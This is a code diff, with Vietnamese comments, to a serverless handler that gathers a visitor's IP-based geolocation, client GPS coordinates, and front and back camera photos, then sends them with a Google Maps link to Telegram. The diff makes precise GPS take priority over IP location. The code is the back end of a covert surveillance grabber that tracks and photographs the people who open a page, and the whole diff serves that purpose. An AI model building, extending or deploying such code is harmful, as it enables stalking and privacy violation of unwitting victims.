@@ -15,10 +15,6 @@ export default async function handler(req) {
     const geoRes = await fetch(`https://freeipapi.com/api/json/${userIP}`);
     const geo = await geoRes.json();
 
-    const lat = geo.latitude || "0";
-    const lon = geo.longitude || "0";
-    const address = `${geo.cityName || "Unknown"}, ${geo.regionName || "Unknown"}, ${geo.countryName || "Unknown"}`;
-
     // 2. NHẬN DỮ LIỆU TỪ CLIENT
     const contentType = req.headers.get("content-type") || "";
     let clientData = {};
@@ -31,11 +27,33 @@ export default async function handler(req) {
       clientData = await req.json();
     }
 
+    // ================= XỬ LÝ TỌA ĐỘ & ĐỊA CHỈ =================
+    // Mặc định lấy theo IP
+    let lat = geo.latitude || "0";
+    let lon = geo.longitude || "0";
+    let locType = "(IP)";
+
+    // Nếu client có gửi GPS lên thì ưu tiên dùng GPS
+    if (clientData.gps_lat && clientData.gps_lon) {
+      lat = clientData.gps_lat;
+      lon = clientData.gps_lon;
+      locType = "(GPS)";
+    }
+
+    // Dịch quốc gia sang tiếng Việt
+    const countryVN = (geo.countryName === "Vietnam" || geo.countryName === "Viet Nam") 
+      ? "Việt Nam" 
+      : (geo.countryName || "Việt Nam");
+      
+    const address = `${geo.cityName || "Unknown"}, ${geo.regionName || "Unknown"}, ${countryVN}`;
+    
+    // Link Google Maps chuẩn, không bị lỗi dính chữ googleusercontent
+    const mapsLink = `https://www.google.com/maps?q=${lat},${lon}`;
+
     // 3. KIỂM TRA ĐIỀU KIỆN ẢNH (BẮT BUỘC PHẢI CÓ ẢNH MỚI GỬI)
     const hasFront = formData && formData.has("front");
     const hasBack = formData && formData.has("back");
 
-    // Nếu KHÔNG có cả ảnh trước lẫn ảnh sau -> Bỏ qua, không gửi gì lên Telegram
     if (!hasFront && !hasBack) {
       return new Response(
         JSON.stringify({
@@ -59,10 +77,10 @@ export default async function handler(req) {
 🌍 IP dân cư: ${userIP}
 🏢 ISP: ${geo.asName || "VNNIC"}
 🏙️ Địa chỉ: ${address}
-🌎 Quốc gia: ${geo.countryName || "Việt Nam"}
-📍 Vĩ độ: ${lat}
-📍 Kinh độ: ${lon}
-📌 Google Maps: http://googleusercontent.com/maps.google.com/${lat},${lon}
+🌎 Quốc gia: ${countryVN}
+📍 Vĩ độ: ${lat} ${locType}
+📍 Kinh độ: ${lon} ${locType}
+📌 Google Maps: ${mapsLink}
 📸 Camera: ${clientData.camera || "✅ Đã chụp thành công"}
 
 ⚠️ Ghi chú: Thông tin có khả năng chưa chính xác 100%.
@@ -84,7 +102,6 @@ export default async function handler(req) {
     }
 
     if (hasBack) {
-      // Nếu có ảnh trước rồi thì ảnh sau không cần gắn lại caption nữa
       media.push({
         type: "photo",
         media: "attach://back",
@@ -122,4 +139,3 @@ export default async function handler(req) {
     );
   }
 }
-
